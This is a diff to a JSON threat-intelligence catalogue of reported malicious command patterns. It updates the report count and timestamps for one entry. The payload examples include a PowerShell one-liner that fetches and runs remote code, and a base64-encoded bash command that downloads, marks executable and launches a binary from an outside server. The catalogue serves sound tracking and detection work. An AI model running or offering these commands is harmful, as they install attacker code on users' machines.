@@ -904,6 +904,20 @@
     ]
   },
   {
+    "Pattern": "iwr <URL> -UseBasicParsing | Out-Null;iex(irm <URL>);exit",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 2,
+    "FirstSeen": "2026-12-12T09:53:37.989000+00:00",
+    "LastSeen": "2026-12-12T15:07:25.458000+00:00",
+    "ReportIds": [
+      "cmxk8m35c079g0oml37l900v8",
+      "cmxkjtmiv07c70omlzt30433v"
+    ],
+    "PayloadExamples": [
+      "iwr https://ballardinteractive[.]com/OT -UseBasicParsing | Out-Null;iex(irm nersdeoyioyrpr[.]com/h);exit"
+    ]
+  },
+  {
     "Pattern": "(irm '<URL>' -UserAgent 'WUA/<WUA_ID>' -Headers @{'X-WUA'='<WUA_ID>'})|iex",
     "DistinctPayloadCount": 1,
     "ReportCount": 1,
@@ -1278,19 +1292,6 @@
     ],
     "PayloadExamples": [
       "echo \"Y3VybCAtcyAtbyAvdG1wL2Nocm9tZSBodHRwOi8vODUuMTkzLjY4LjI0NC9kL3U0NzU3NjQ5MDsgY2htb2QgK3ggL3RtcC9jaHJvbWU7IC90bXAvY2hyb21lID4gL2Rldi9udWxsIDI+JjEgJiBkaXNvd24=\" | base64 -d | bash ; curl -fsS 'https://t-trustresnew[.]com/x/wp' >/dev/null"
-    ]
-  },
-  {
-    "Pattern": "iwr <URL> -UseBasicParsing | Out-Null;iex(irm <URL>);exit",
-    "DistinctPayloadCount": 1,
-    "ReportCount": 1,
-    "FirstSeen": "2026-12-12T09:53:37.989000+00:00",
-    "LastSeen": "2026-12-12T09:53:37.989000+00:00",
-    "ReportIds": [
-      "cmxk8m35c079g0oml37l900v8"
-    ],
-    "PayloadExamples": [
-      "iwr https://ballardinteractive[.]com/OT -UseBasicParsing | Out-Null;iex(irm nersdeoyioyrpr[.]com/h);exit"
     ]
   },
   {
